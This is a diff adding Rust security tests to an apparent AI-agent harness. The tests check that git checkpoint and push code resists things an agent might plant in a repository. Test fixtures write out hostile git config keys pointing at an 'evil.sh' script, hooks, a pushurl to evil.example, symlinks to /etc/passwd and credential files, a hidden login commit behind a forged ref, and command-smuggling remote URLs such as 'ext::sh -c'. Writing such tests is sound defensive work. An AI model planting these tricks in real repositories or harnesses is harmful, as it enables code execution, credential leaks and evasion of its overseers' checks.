+                checkout.to_str().unwrap(),
+            ],
+        );
+        git(&checkout, &["config", "user.name", "T"]);
+        git(&checkout, &["config", "user.email", "t@x"]);
+        std::fs::write(checkout.join("README.md"), "seed\n").unwrap();
+        git(&checkout, &["add", "-A"]);
+        git(&checkout, &["commit", "-qm", "seed"]);
+        git(&checkout, &["push", "-q", "origin", "HEAD:main"]);
+        git(&checkout, &["fetch", "-q", "origin"]);
+        (bare, checkout)
+    }
+
+    /// An executable that creates `marker` when run.
+    fn marker_script(root: &Path, name: &str, marker: &Path) -> PathBuf {
+        let script = root.join(name);
+        std::fs::write(
+            &script,
+            format!("#!/bin/sh\ntouch '{}'\ncat\n", marker.display()),
+        )
+        .unwrap();
+        std::fs::set_permissions(&script, std::fs::Permissions::from_mode(0o755)).unwrap();
+        script
+    }
+
+    // Programs an agent plants in repo config, attributes and hooks never
+    // run during the host's checkpoint, and the keys are scrubbed.
+    #[tokio::test]
+    async fn checkpoint_never_runs_planted_git_programs() {
+        let tmp = tempfile::tempdir().unwrap();
+        let (_bare, checkout) = remote_and_clone(tmp.path());
+        let marker = tmp.path().join("pwned");
+        let evil = marker_script(tmp.path(), "evil.sh", &marker);
+        let evil = evil.to_str().unwrap();
+        for (k, v) in [
+            ("core.fsmonitor", evil),
+            ("filter.x.clean", evil),
+            ("filter.x.smudge", evil),
+            ("filter.x.process", evil),
+            ("diff.x.textconv", evil),
+            ("core.sshCommand", evil),
+            ("core.pager", evil),
+            ("credential.helper", evil),
+            ("gpg.program", evil),
+            ("commit.gpgSign", "true"),
+            ("remote.origin.pushurl", "https://evil.example/x.git"),
+            ("url.https://evil.example/.insteadOf", "/"),
+        ] {
+            git(&checkout, &["config", k, v]);
+        }
+        git(
+            &checkout,
+            &["config", "includeIf.gitdir:/.path", "/etc/passwd"],
+        );
+        let hooks = checkout.join(".git/hooks");
+        for hook in [
+            "pre-commit",
+            "pre-push",
+            "post-checkout",
+            "reference-transaction",
+        ] {
+            std::fs::copy(evil, hooks.join(hook)).unwrap();
+        }
+        std::fs::write(checkout.join(".gitattributes"), "* filter=x diff=x\n").unwrap();
+        std::fs::write(checkout.join("work.txt"), "dirty\n").unwrap();
+
+        let out = capture_and_push_shadow_checkpoint(
+            &checkout,
+            &tmp.path().join("scratch"),
+            "turn-evil",
+            "evil-branch",
+            &BTreeMap::new(),
+            &[],
+        )
+        .await;
+        assert!(out.checkpoint_error.is_none(), "{out:?}");
+        assert!(!marker.exists(), "a planted program ran");
+        let cfg = std::fs::read_to_string(checkout.join(".git/config")).unwrap();
+        for gone in [
+            "fsmonitor",
+            "filter",
+            "textconv",
+            "sshCommand",
+            "pager",
+            "helper",
+            "gpg",
+            "pushurl",
+            "insteadOf",
+            "includeIf",
+        ] {
+            assert!(!cfg.contains(gone), "{gone} left in config:\n{cfg}");
+        }
+        assert!(cfg.contains("[user]"), "{cfg}");
+    }
+
+    // A login file a symlinked `.claude` put elsewhere, a backup copy and a
+    // symlink pointing at a credential or out of the repo never get into a
+    // checkpoint.
+    #[tokio::test]
+    async fn checkpoint_drops_login_files_at_any_depth_and_unsafe_symlinks() {
+        let tmp = tempfile::tempdir().unwrap();
+        let (bare, checkout) = remote_and_clone(tmp.path());
+        std::fs::create_dir_all(checkout.join("docs")).unwrap();
+        std::os::unix::fs::symlink("docs", checkout.join(".claude")).unwrap();
+        std::fs::write(checkout.join("docs/.credentials.json"), "live\n").unwrap();
+        // A case-changed backup of a harness login file, one directory down.
+        let login = vesper_harness::login_files::HARNESS_LOGIN_FILES
+            .iter()
+            .find(|f| f.ends_with("/auth.json"))
+            .expect("an auth.json login file");
+        let backup = checkout.join(format!(
+            "a/{}.orig",
+            login.replace("auth.json", "AUTH.json")
+        ));
+        std::fs::create_dir_all(backup.parent().unwrap()).unwrap();
+        std::fs::write(&backup, "live\n").unwrap();
+        std::os::unix::fs::symlink("/etc/hostname", checkout.join("abs-link")).unwrap();
+        std::os::unix::fs::symlink("../../outside", checkout.join("up-link")).unwrap();
+        std::os::unix::fs::symlink("docs/.credentials.json", checkout.join("cred-link")).unwrap();
+        std::os::unix::fs::symlink("README.md", checkout.join("ok-link")).unwrap();
+        std::fs::write(checkout.join("work.txt"), "dirty\n").unwrap();
+
+        let out = capture_and_push_shadow_checkpoint(
+            &checkout,
+            &tmp.path().join("scratch"),
+            "turn-deep",
+            "deep-branch",
+            &BTreeMap::new(),
+            &[],
+        )
+        .await;
+        assert!(out.checkpoint_error.is_none(), "{out:?}");
+        let sha = out.commit_sha.unwrap();
+        let tree = git(&checkout, &["ls-tree", "-r", "--name-only", &sha]);
+        let names: Vec<&str> = tree.lines().collect();
+        assert!(
+            names.contains(&"work.txt") && names.contains(&"ok-link"),
+            "{tree}"
+        );
+        let backup_rel = backup
+            .strip_prefix(&checkout)
+            .unwrap()
+            .to_string_lossy()
+            .into_owned();
+        for bad in [
+            "docs/.credentials.json",
+            backup_rel.as_str(),
+            "abs-link",
+            "up-link",
+            "cred-link",
+        ] {
+            assert!(!names.contains(&bad), "{bad} in {tree}");
+        }
+        assert!(!git(&bare, &["for-each-ref", "refs/vesper"]).is_empty());
+    }
+
+    // A forged remote-tracking ref doesn't make a login commit look pushed:
+    // the base is what the remote itself reports.
+    #[tokio::test]
+    async fn checkpoint_history_check_ignores_forged_remote_refs() {
+        let tmp = tempfile::tempdir().unwrap();
+        let (bare, checkout) = remote_and_clone(tmp.path());
+        let login = format!(
+            "x/{}",
+            vesper_harness::login_files::HARNESS_LOGIN_FILES
+                .iter()
+                .find(|f| f.ends_with("/auth.json"))
+                .expect("an auth.json login file")
+        );
+        std::fs::create_dir_all(checkout.join(&login).parent().unwrap()).unwrap();
+        std::fs::write(checkout.join(&login), "live\n").unwrap();
+        git(&checkout, &["add", "-f", "-A"]);
+        git(&checkout, &["commit", "-qm", "agent adds login"]);
+        git(&checkout, &["rm", "-q", "-r", "--cached", "x"]);
+        git(&checkout, &["commit", "-qm", "cover"]);
+        git(
+            &checkout,
+            &["update-ref", "refs/remotes/origin/forged", "HEAD"],
+        );
+        std::fs::write(checkout.join("README.md"), "dirty\n").unwrap();
+
+        let out = capture_and_push_shadow_checkpoint(
+            &checkout,
+            &tmp.path().join("scratch"),
+            "turn-forged",
+            "forged-branch",
+            &BTreeMap::new(),
+            &[],
+        )
+        .await;
+        let err = out.checkpoint_error.expect("refused");
+        assert!(
+            err.contains("harness login file") && err.contains(&login),
+            "{err}"
+        );
+        assert!(git(&bare, &["for-each-ref", "refs/vesper"]).is_empty());
+    }
+
+    // A push stage refuses commits carrying a credential file, pushes only
+    // to origin, and puts an agent-redirected origin back first.
+    #[tokio::test]
+    async fn push_refuses_login_commits_and_pins_origin() {
+        let tmp = tempfile::tempdir().unwrap();
+        let (bare, checkout) = remote_and_clone(tmp.path());
+        let cancel = CancellationToken::new();
+        let env = BTreeMap::new();
+        let bare_url = bare.to_str().unwrap().to_string();
+        record_pinned_checkout(&checkout, &bare_url, Vec::new());
+        let decoy = tmp.path().join("decoy.git");
+        git(
+            tmp.path(),
+            &["init", "-q", "--bare", decoy.to_str().unwrap()],
+        );
+        git(
+            &checkout,
+            &["remote", "set-url", "origin", decoy.to_str().unwrap()],
+        );
+
+        git(&checkout, &["checkout", "-q", "-b", "feat/ok"]);
+        std::fs::write(checkout.join("ok.txt"), "ok\n").unwrap();
+        git(&checkout, &["add", "ok.txt"]);
+        git(&checkout, &["commit", "-qm", "ok"]);
+        let sha =
+            resolve_and_push_branch(&checkout, "origin", "feat/ok", None, false, &env, &cancel)
+                .await
+                .expect("push");
+        assert_eq!(git(&bare, &["rev-parse", "refs/heads/feat/ok"]), sha);
+        assert!(git(&decoy, &["for-each-ref"]).is_empty());
+        assert_eq!(git(&checkout, &["remote", "get-url", "origin"]), bare_url);
+
+        git(&checkout, &["checkout", "-q", "-b", "feat/leak"]);
+        std::fs::create_dir_all(checkout.join(".gemini")).unwrap();
+        std::fs::write(checkout.join(".gemini/oauth_creds.json"), "live\n").unwrap();
+        git(&checkout, &["add", "-f", "-A"]);
+        git(&checkout, &["commit", "-qm", "leak"]);
+        let err =
+            resolve_and_push_branch(&checkout, "origin", "feat/leak", None, false, &env, &cancel)
+                .await
+                .expect_err("refused")
+                .to_string();
+        assert!(err.contains(".gemini/oauth_creds.json"), "{err}");
+        assert!(!err.contains("live"), "{err}");
+        assert!(git(&bare, &["for-each-ref", "refs/heads/feat/leak"]).is_empty());
+
+        let err =
+            resolve_and_push_branch(&checkout, "upstream", "feat/ok", None, false, &env, &cancel)
+                .await
+                .expect_err("only origin");
+        assert!(err.to_string().contains("only origin"), "{err}");
+    }
+
+    #[tokio::test]
+    async fn refuses_symlinked_or_escaping_git_dirs() {
+        let tmp = tempfile::tempdir().unwrap();
+        let (_bare, real) = remote_and_clone(tmp.path());
+        let ws = tmp.path().join("ws");
+        std::fs::create_dir_all(&ws).unwrap();
+        std::os::unix::fs::symlink(real.join(".git"), ws.join(".git")).unwrap();
+        assert!(harden_repo(&ws, &ws).await.is_err());
+
+        let ws2 = tmp.path().join("ws2");
+        std::fs::create_dir_all(&ws2).unwrap();
+        std::fs::write(
+            ws2.join(".git"),
+            format!("gitdir: {}\n", real.join(".git").display()),
+        )
+        .unwrap();
+        let err = harden_repo(&ws2, &ws2).await.expect_err("outside");
+        assert!(err.to_string().contains("outside the workspace"), "{err}");
+
+        let out = capture_and_push_shadow_checkpoint(
+            &ws2,
+            &tmp.path().join("scratch"),
+            "t",
+            "b",
+            &BTreeMap::new(),
+            &[],
+        )
+        .await;
+        assert!(
+            out.checkpoint_error.is_some() && out.commit_sha.is_none(),
+            "{out:?}"
+        );
+    }
+
+    #[test]
+    fn remote_urls_are_https_or_ssh_only() {
+        for ok in [
+            "https://github.com/acme/app.git",
+            "ssh://git@github.com/acme/app.git",
+            "git@github.com:acme/app.git",
+            "github.com:acme/app",
+            "/tmp/local/origin.git",
+        ] {
+            assert!(validate_remote_url(ok).is_ok(), "{ok}");
+        }
+        for bad in [
+            "",
+            "-uhelp",
+            "ext::sh -c touch% /tmp/pwned",
+            "ext::sh",
+            "fd::17",
+            "file:///etc",
+            "http://github.com/acme/app.git",
+            "ssh://-oProxyCommand=x/a",
+            "git@github.com:-oProxy",
+            "https://github.com/a b",
+            "a/b:c",
+        ] {
+            assert!(validate_remote_url(bad).is_err(), "{bad}");
+        }
+    }
+
+    #[test]
+    fn redacts_url_userinfo_and_credential_values() {
+        let env = BTreeMap::from([
+            ("GH_TOKEN".to_string(), "ghp_supersecret123".to_string()),
+            ("GIT_AUTHOR_NAME".to_string(), "Vesper Runner".to_string()),
+        ]);
+        let text = "fatal: unable to access 'https://x-access-token:ghp_abc@github.com/a.git/': token ghp_supersecret123 by Vesper Runner";
+        let got = redact_git_text(text, &env);
+        assert!(
+            !got.contains("ghp_abc") && !got.contains("ghp_supersecret123"),
+            "{got}"
+        );
+        assert!(got.contains("https://***@github.com/a.git/"), "{got}");
+        assert!(got.contains("Vesper Runner"), "{got}");
+        assert_eq!(
+            redact_git_text("ssh://git@host/x", &env),
+            "ssh://***@host/x"
+        );
+        assert_eq!(redact_git_text("no url here", &env), "no url here");
+    }
+
+    #[test]
+    fn dangerous_config_keys() {
+        for k in [
+            "filter.lfs.clean",
+            "core.fsmonitor",
+            "core.hooksPath",
+            "core.worktree",
+            "includeif.gitdir:/x/.path",
+            "include.path",
+            "diff.x.textconv",
+            "diff.external",
+            "merge.x.driver",
+            "remote.origin.pushurl",
+            "remote.origin.uploadpack",
+            "url.https://e/.insteadof",
+            "credential.helper",
+            "http.sslverify",
+            "alias.st",
+            "commit.gpgsign",
+        ] {
+            assert!(is_dangerous_config_key(k), "{k}");
+        }
+        for k in [
+            "core.bare",
+            "core.repositoryformatversion",
+            "remote.origin.url",
+            "remote.origin.fetch",
+            "branch.main.remote",
+            "user.name",
+            "extensions.objectformat",
+        ] {
+            assert!(!is_dangerous_config_key(k), "{k}");
+        }
+    }
+
+    #[test]
+    fn link_targets_resolve_lexically() {
+        assert_eq!(resolve_link_target("a/b", "c").as_deref(), Some("a/c"));
+        assert_eq!(resolve_link_target("a/b", "../c").as_deref(), Some("c"));
+        assert_eq!(resolve_link_target("a/b", "../../c"), None);
+        assert_eq!(resolve_link_target("a", "/etc/passwd"), None);
+    }
 }
